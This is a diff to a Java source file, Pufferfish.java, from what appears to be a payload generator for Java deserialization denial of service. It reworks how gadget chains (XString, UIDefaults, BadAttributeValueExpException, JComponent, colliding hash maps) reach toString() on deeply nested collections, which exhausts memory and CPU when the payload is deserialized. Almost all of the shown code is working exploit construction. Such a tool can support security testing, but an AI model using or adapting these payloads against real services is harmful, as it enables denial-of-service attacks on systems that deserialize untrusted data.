@@ -23,17 +23,23 @@ import java.util.concurrent.ConcurrentHashMap;
  * which returns a string that holds the text of every path, so the computation consumes
  * memory as well as time (it is resource-monotonic).
  *
- * A trampoline reaches the top node's toString() during deserialization. The known chains split
- * into two parts, exposed as two parameters so that their combinations are covered:
+ * The payload reaches the top node's toString() through a trampoline. A trampoline is named by the
+ * method it reaches on the node: here that method is always toString(), the child-recursive method
+ * the technique needs. The `trampoline` parameter is a chain of `method:gadget` links, written
+ * primary first:
  *
- * - `trampoline`: the deserialization callback that invokes the comparison (or, for `badattribute`,
- *   the conversion directly). `jcomponent` compares by equals() without hashing; the hash tables
- *   compare two colliding maps and hash the top node first; `badattribute` converts directly.
- * - `stringifier`: how the comparison reaches toString(). `xstring` and `xstringforfsb` are objects
- *   whose equals() converts the other object; `uidefaults` is a map whose get() converts an absent
- *   key. `badattribute` ignores the stringifier.
+ * - The first link is the required `tostring` link, the gadget whose reached method is toString():
+ *   `xstring` and `xstringforfsb` (an object whose equals() converts the other object), `uidefaults`
+ *   (a map whose get() converts an absent key), or `badattribute` (a readObject that converts a field
+ *   directly). Omitting the gadget (`tostring`) uses `xstring`.
+ * - A `tostring` link other than `badattribute` is reached by one `equals` trigger link that calls it:
+ *   `hashmap`, `hashtable` and `concurrenthashmap` compare two colliding maps and hash the top node
+ *   first; `jcomponent` compares by equals() without hashing. Omitting the trigger uses `jcomponent`.
+ *   `badattribute` reaches toString() on its own and takes no trigger link.
  *
- * The classes follow the GadgetBuilder catalog of toString trampolines and equality trampolines.
+ * The chain must begin with a `tostring` link, because toString() is the method the technique needs;
+ * a chain that names only a trigger (for example `equals:hashmap`) is a usage error. The classes
+ * follow the GadgetBuilder catalog of toString trampolines and equality trampolines.
  */
 final class Pufferfish implements Technique {
     static final String[] NODES = {
@@ -44,19 +50,28 @@ final class Pufferfish implements Technique {
     static final String XSTRINGFORFSB = "com.sun.org.apache.xpath.internal.objects.XStringForFSB";
     static final String TEXTMAP = "javax.swing.UIDefaults$TextAndMnemonicHashMap";
 
-    /** The trampolines (deserialization triggers), in the order they are offered. */
-    static final List<Trampoline> TRAMPOLINES = Arrays.asList(
-            new JComponentTrampoline(),
-            new MapTrampoline("hashmap"),
-            new MapTrampoline("hashtable"),
-            new MapTrampoline("concurrenthashmap"),
-            new BadAttributeTrampoline());
+    /** The method of the required first link of the chain (the child-recursive method). */
+    static final String TOSTRING = "tostring";
+    /** The method of a trigger link. */
+    static final String EQUALS = "equals";
 
-    /** The stringifiers (how a comparison reaches toString), in the order they are offered. */
-    static final List<Stringifier> STRINGIFIERS = Arrays.asList(
-            new XStringStringifier("xstring", XSTRING),
-            new XStringStringifier("xstringforfsb", XSTRINGFORFSB),
-            new UIDefaultsStringifier());
+    static final String DEFAULT_TOSTRING = "xstring";
+    static final String DEFAULT_TRIGGER = "jcomponent";
+    static final String DEFAULT_TRAMPOLINE = TOSTRING;
+
+    /** The `tostring` gadgets (classes whose reached method is toString()), in the order they are offered. */
+    static final List<Terminal> TERMINALS = Arrays.asList(
+            new XStringTerminal("xstring", XSTRING),
+            new XStringTerminal("xstringforfsb", XSTRINGFORFSB),
+            new UIDefaultsTerminal(),
+            new BadAttributeTerminal());
+
+    /** The `equals` trigger gadgets (classes that call a tostring gadget), in the order they are offered. */
+    static final List<Trigger> TRIGGERS = Arrays.asList(
+            new JComponentTrigger(),
+            new MapTrigger("hashmap"),
+            new MapTrigger("hashtable"),
+            new MapTrigger("concurrenthashmap"));
 
     @Override
     public String id() {
@@ -79,10 +94,7 @@ final class Pufferfish implements Technique {
                 Param.integer("depth", 40, 1, 10000, "Number of levels of nodes"),
                 Param.integer("width", 2, 2, 64, "Number of nodes per level; each contains all nodes of the next level"),
                 Param.choice("node", "arraydeque", NODES, "Collection class of the nodes"),
-                Param.choice("trampoline", "jcomponent", names(TRAMPOLINES),
-                        "Deserialization callback that reaches the top node's toString(). " + describe(TRAMPOLINES)),
-                Param.choice("stringifier", "xstring", names(STRINGIFIERS),
-                        "How the comparison reaches toString() (ignored by badattribute). " + describe(STRINGIFIERS)),
+                Param.string("trampoline", DEFAULT_TRAMPOLINE, trampolineDescription()),
                 Param.choice("marker", "all", MARKERS,
                         "all: a string in every node but the first of each level; needed: only in nodes whose"
                                 + " parents are sets, which would otherwise keep one of the equal nodes"));
@@ -94,18 +106,25 @@ final class Pufferfish implements Technique {
         long depth = (Long) params.get("depth");
         int width = ((Long) params.get("width")).intValue();
         String node = (String) params.get("node");
-        Trampoline trampoline = find(TRAMPOLINES, (String) params.get("trampoline"));
-        Stringifier stringifier = find(STRINGIFIERS, (String) params.get("stringifier"));
+        Chain chain = parseChain((String) params.get("trampoline"));
         boolean allMarkers = params.get("marker").equals("all");
 
         // The top node is the object whose toString() the trampoline reaches. It is built empty,
         // the trampoline is built around it, and the levels are added to it afterwards, so that
         // building the trampoline stays cheap.
         Collection top = newNode(node);
-        // A trampoline that reaches toString() while it is written holds a placeholder in place of
-        // the top node, and the stream writes the top node in its place (replaceObject below).
-        final Collection placeholder = trampoline.placeholderAtWrite() ? newNode(node) : top;
-        Object root = trampoline.build(placeholder, stringifier);
+        Object root;
+        final Collection placeholder;
+        if (chain.trigger != null) {
+            // A trigger that reaches toString() while it is written holds a placeholder in place of
+            // the top node, and the stream writes the top node in its place (replaceObject below).
+            placeholder = chain.trigger.placeholderAtWrite() ? newNode(node) : top;
+            root = chain.trigger.build(chain.terminal.pair(placeholder));
+        } else {
+            // A self-triggering tostring gadget (badattribute) holds the top node directly.
+            placeholder = top;
+            root = chain.terminal.standalone(top);
+        }
 
         List<Collection> parents = Collections.singletonList(top);
         for (long level = 0; level < depth; level++) {
@@ -143,12 +162,107 @@ final class Pufferfish implements Technique {
         return SerialDos.newNode(kind);
     }
 
+    // ---- the trampoline chain -----------------------------------------------------------------
+
+    /** A resolved chain: the required tostring gadget and the trigger that calls it (null for badattribute). */
+    static final class Chain {
+        final Terminal terminal;
+        final Trigger trigger;
+
+        Chain(Terminal terminal, Trigger trigger) {
+            this.terminal = terminal;
+            this.trigger = trigger;
+        }
+    }
+
+    /**
+     * Parses and validates the `trampoline` chain. The first link must name the `tostring` method;
+     * a trigger link is required for every tostring gadget but badattribute, and forbidden for it.
+     */
+    static Chain parseChain(String spec) throws Main.Failure {
+        String[] links = spec.split(",", -1);
+        String[] first = splitLink(links[0]);
+        if (!first[0].equals(TOSTRING)) {
+            throw usage("the chain must begin with a " + TOSTRING + " link (pufferfish reaches the node's"
+                    + " toString()), got '" + links[0] + "'");
+        }
+        Terminal terminal = terminal(first[1] != null ? first[1] : DEFAULT_TOSTRING);
+
+        if (!terminal.needsTrigger()) {
+            if (links.length > 1) {
+                throw usage("the " + terminal.name() + " trampoline reaches toString() on its own; it takes no"
+                        + " trigger link, got '" + spec + "'");
+            }
+            return new Chain(terminal, null);
+        }
+        if (links.length > 2) {
+            throw usage("a chain has at most one trigger link after " + TOSTRING + ", got '" + spec + "'");
+        }
+        String triggerGadget = DEFAULT_TRIGGER;
+        if (links.length == 2) {
+            String[] second = splitLink(links[1]);
+            if (!second[0].equals(EQUALS)) {
+                throw usage("the trigger link must name the " + EQUALS + " method, got '" + links[1] + "'");
+            }
+            if (second[1] != null) triggerGadget = second[1];
+        }
+        return new Chain(terminal, trigger(triggerGadget));
+    }
+
+    /** Splits a `method` or `method:gadget` link into {method, gadget-or-null}. */
+    static String[] splitLink(String link) throws Main.Failure {
+        int colon = link.indexOf(':');
+        if (colon < 0) {
+            if (link.isEmpty()) throw usage("a chain link is empty");
+            return new String[] {link, null};
+        }
+        if (link.indexOf(':', colon + 1) >= 0) throw usage("a chain link has more than one ':': '" + link + "'");
+        String method = link.substring(0, colon);
+        String gadget = link.substring(colon + 1);
+        if (method.isEmpty() || gadget.isEmpty()) throw usage("a chain link is malformed: '" + link + "'");
+        return new String[] {method, gadget};
+    }
+
+    static Terminal terminal(String gadget) throws Main.Failure {
+        for (Terminal t : TERMINALS) if (t.name().equals(gadget)) return t;
+        throw usage("unknown " + TOSTRING + " gadget '" + gadget + "' (one of " + join(names(TERMINALS)) + ")");
+    }
+
+    static Trigger trigger(String gadget) throws Main.Failure {
+        for (Trigger t : TRIGGERS) if (t.name().equals(gadget)) return t;
+        throw usage("unknown " + EQUALS + " gadget '" + gadget + "' (one of " + join(names(TRIGGERS)) + ")");
+    }
+
+    static Main.Failure usage(String message) {
+        return new Main.Failure(Main.EXIT_USAGE, "parameter trampoline: " + message);
+    }
+
+    /** The help text for the `trampoline` parameter, built from the catalog. */
+    static String trampolineDescription() {
+        return "Chain that reaches the top node's toString(), as comma-separated method:gadget links,"
+                + " primary first. The first link is " + TOSTRING + " (required): " + describe(TERMINALS)
+                + "; omit the gadget (" + TOSTRING + ") to use " + DEFAULT_TOSTRING + ". A " + TOSTRING
+                + " link other than badattribute is reached by one " + EQUALS + " trigger link ("
+                + join(names(TRIGGERS)) + "; default " + DEFAULT_TRIGGER + "): " + describe(TRIGGERS)
+                + ". Examples: " + TOSTRING + "; " + TOSTRING + ":uidefaults," + EQUALS + ":hashmap"
+                + "; " + TOSTRING + ":badattribute.";
+    }
+
     // ---- helpers over the catalog lists -------------------------------------------------------
 
     static String[] names(List<? extends Named> items) {
         String[] out = new String[items.size()];
         for (int i = 0; i < out.length; i++) out[i] = items.get(i).name();
         return out;
+    }
+
+    static String join(String[] items) {
+        StringBuilder b = new StringBuilder();
+        for (String s : items) {
+            if (b.length() > 0) b.append(", ");
+            b.append(s);
+        }
+        return b.toString();
     }
 
     static String describe(List<? extends Named> items) {
@@ -158,13 +272,6 @@ final class Pufferfish implements Technique {
             b.append(n.name()).append(": ").append(n.describe());
         }
         return b.toString();
-    }
-
-    static <T extends Named> T find(List<T> items, String name) {
-        for (T t : items) {
-            if (t.name().equals(name)) return t;
-        }
-        throw new IllegalArgumentException(name);
     }
 
     interface Named {
@@ -235,25 +342,34 @@ final class Pufferfish implements Technique {
         return table;
     }
 
-    // ---- stringifiers -------------------------------------------------------------------------
+    // ---- tostring gadgets ---------------------------------------------------------------------
 
     /**
-     * A way for a comparison to reach the top node's toString(). It returns the pair of objects the
-     * trampoline compares: comparing `pair[0].equals(pair[1])` reaches the node's toString().
+     * A `tostring` gadget: a class whose reached method is the node's toString(). One that needs a
+     * trigger returns, from pair(), the pair of objects the trigger compares; the self-triggering
+     * badattribute returns, from standalone(), the root object that reaches toString() on its own.
      */
-    interface Stringifier extends Named {
-        /** Whether reaching toString() hashes the node (so a child-recursive hashCode() runs SerialDOS). */
-        boolean hashesNode();
+    interface Terminal extends Named {
+        /** Whether a trigger must call this gadget (false only for the self-triggering badattribute). */
+        boolean needsTrigger();
 
-        Object[] pair(Collection node) throws Exception;
+        /** The pair a trigger compares to reach the node's toString(); comparing pair[0] with pair[1] reaches it. */
+        default Object[] pair(Collection node) throws Exception {
+            throw new UnsupportedOperationException(name());
+        }
+
+        /** The root object that reaches the node's toString() without a trigger. */
+        default Object standalone(Collection node) throws Exception {
+            throw new UnsupportedOperationException(name());
+        }
     }
 
     /** `xstring` and `xstringforfsb`: an object whose equals() converts the other object to a string. */
-    static final class XStringStringifier implements Stringifier {
+    static final class XStringTerminal implements Terminal {
         private final String kind;
         private final String className;
 
-        XStringStringifier(String kind, String className) {
+        XStringTerminal(String kind, String className) {
             this.kind = kind;
             this.className = className;
         }
@@ -269,8 +385,8 @@ final class Pufferfish implements Technique {
         }
 
         @Override
-        public boolean hashesNode() {
-            return false;
+        public boolean needsTrigger() {
+            return true;
         }
 
         @Override
@@ -284,7 +400,7 @@ final class Pufferfish implements Technique {
      * `uidefaults`: the node is a key in a plain map, compared against a TextAndMnemonicHashMap,
      * whose get() calls the key's toString() when the key is absent. The lookup hashes the node.
      */
-    static final class UIDefaultsStringifier implements Stringifier {
+    static final class UIDefaultsTerminal implements Terminal {
         @Override
         public String name() {
             return "uidefaults";
@@ -296,7 +412,7 @@ final class Pufferfish implements Technique {
         }
 
         @Override
-        public boolean hashesNode() {
+        public boolean needsTrigger() {
             return true;
         }
 
@@ -309,15 +425,57 @@ final class Pufferfish implements Technique {
         }
     }
 
-    // ---- trampolines --------------------------------------------------------------------------
+    /**
+     * badattribute: BadAttributeValueExpException.readObject calls val.toString() on a non-string
+     * val when no security manager is set, which reaches the top node's toString() directly, without
+     * an equality test and without hashing the node. The public constructor converts its argument to
+     * a string, so the top node is set into the val field after construction. JDK-8019292 replaced the
+     * toString() call with an identity-hash string; on a runtime with that fix (Java 17 and later in
+     * testing) val is declared as a String and this gadget is a usage error.
+     */
+    static final class BadAttributeTerminal implements Terminal {
+        @Override
+        public String name() {
+            return "badattribute";
+        }
 
-    /** A deserialization trigger that reaches the top node's toString(), through a stringifier or directly. */
-    interface Trampoline extends Named {
-        /** Whether the trampoline reaches toString() while it is written, so the node needs a placeholder. */
+        @Override
+        public String describe() {
+            return "BadAttributeValueExpException.readObject() reaches toString() directly, only on a"
+                    + " runtime without the JDK-8019292 fix (Java 8, 11)";
+        }
+
+        @Override
+        public boolean needsTrigger() {
+            return false;
+        }
+
+        @Override
+        public Object standalone(Collection node) throws Exception {
+            Class<?> c = Class.forName("javax.management.BadAttributeValueExpException");
+            Field val = c.getDeclaredField("val");
+            val.setAccessible(true);
+            if (!val.getType().isAssignableFrom(node.getClass())) {
+                throw new Main.Failure(Main.EXIT_USAGE,
+                        "parameter trampoline: the badattribute gadget needs a runtime where"
+                                + " BadAttributeValueExpException.val is Object (before the JDK-8019292 fix,"
+                                + " such as Java 8 or 11); this runtime declares it as " + val.getType().getName());
+            }
+            Object exception = c.getConstructor(Object.class).newInstance((Object) null);
+            val.set(exception, node);
+            return exception;
+        }
+    }
+
+    // ---- equals triggers ----------------------------------------------------------------------
+
+    /** An `equals` trigger: a class that compares the pair of a tostring gadget, reaching its reached method. */
+    interface Trigger extends Named {
+        /** Whether the trigger reaches the comparison while it is written, so the node needs a placeholder. */
         boolean placeholderAtWrite();
 
-        /** Build the root object around the top node (or its placeholder). */
-        Object build(Collection top, Stringifier stringifier) throws Exception;
+        /** Build the root object that compares the gadget's pair. */
+        Object build(Object[] pair) throws Exception;
     }
 
     /**
@@ -327,7 +485,7 @@ final class Pufferfish implements Technique {
      * computed by the table (though `uidefaults` hashes the node in its own get()). JComponent's
      * writeObject looks the properties up the same way, so the node is written through a placeholder.
      */
-    static final class JComponentTrampoline implements Trampoline {
+    static final class JComponentTrigger implements Trigger {
         @Override
         public String name() {
             return "jcomponent";
@@ -344,8 +502,7 @@ final class Pufferfish implements Technique {
         }
 
         @Override
-        public Object build(Collection top, Stringifier stringifier) throws Exception {
-            Object[] pair = stringifier.pair(top);
+        public Object build(Object[] pair) throws Exception {
             javax.swing.JPanel panel = new javax.swing.JPanel();
             panel.putClientProperty(pair[0], "1");
             panel.putClientProperty(pair[1], "2");
@@ -354,16 +511,16 @@ final class Pufferfish implements Technique {
     }
 
     /**
-     * hashmap, hashtable, concurrenthashmap: the trampoline is a hash table that holds two maps
-     * whose hash codes collide ("yy" and "zZ" have the same hash code), so rebuilding it compares
-     * them with AbstractMap.equals. The comparison reaches the stringifier's pair. Rebuilding the
-     * outer map hashes the two inner maps, whose hash codes include the top node's hash code, so a
-     * node with a child-recursive hashCode() runs SerialDOS first; ArrayDeque avoids it.
+     * hashmap, hashtable, concurrenthashmap: the trigger is a hash table that holds two maps whose
+     * hash codes collide ("yy" and "zZ" have the same hash code), so rebuilding it compares them with
+     * AbstractMap.equals. The comparison reaches the gadget's pair. Rebuilding the outer map hashes
+     * the two inner maps, whose hash codes include the top node's hash code, so a node with a
+     * child-recursive hashCode() runs SerialDOS first; ArrayDeque avoids it.
      */
-    static final class MapTrampoline implements Trampoline {
+    static final class MapTrigger implements Trigger {
         private final String kind;
 
-        MapTrampoline(String kind) {
+        MapTrigger(String kind) {
             this.kind = kind;
         }
 
@@ -384,8 +541,7 @@ final class Pufferfish implements Technique {
 
         @Override
         @SuppressWarnings({"rawtypes", "unchecked"})
-        public Object build(Collection top, Stringifier stringifier) throws Exception {
-            Object[] pair = stringifier.pair(top);
+        public Object build(Object[] pair) throws Exception {
             HashMap receiver = new HashMap();
             receiver.put("yy", pair[0]);
             receiver.put("zZ", pair[1]);
@@ -393,47 +549,6 @@ final class Pufferfish implements Technique {
             other.put("yy", pair[1]);
             other.put("zZ", pair[0]);
             return collide(kind, receiver, other);
-        }
-    }
-
-    /**
-     * badattribute: BadAttributeValueExpException.readObject calls val.toString() on a non-string
-     * val when no security manager is set, which reaches the top node's toString() directly, without
-     * an equality test and without hashing the node. The public constructor converts its argument to
-     * a string, so the top node is set into the val field after construction. JDK-8019292 replaced the
-     * toString() call with an identity-hash string; on a runtime with that fix (Java 17 and later in
-     * testing) val is declared as a String and this trampoline is a usage error.
-     */
-    static final class BadAttributeTrampoline implements Trampoline {
-        @Override
-        public String name() {
-            return "badattribute";
-        }
-
-        @Override
-        public String describe() {
-            return "reaches toString() directly, only on a runtime without the JDK-8019292 fix (Java 8, 11)";
-        }
-
-        @Override
-        public boolean placeholderAtWrite() {
-            return false;
-        }
-
-        @Override
-        public Object build(Collection top, Stringifier stringifier) throws Exception {
-            Class<?> c = Class.forName("javax.management.BadAttributeValueExpException");
-            Field val = c.getDeclaredField("val");
-            val.setAccessible(true);
-            if (!val.getType().isAssignableFrom(top.getClass())) {
-                throw new Main.Failure(Main.EXIT_USAGE,
-                        "trampoline badattribute needs a runtime where BadAttributeValueExpException.val is"
-                                + " Object (before the JDK-8019292 fix, such as Java 8 or 11); this runtime"
-                                + " declares it as " + val.getType().getName());
-            }
-            Object exception = c.getConstructor(Object.class).newInstance((Object) null);
-            val.set(exception, top);
-            return exception;
         }
     }
 }
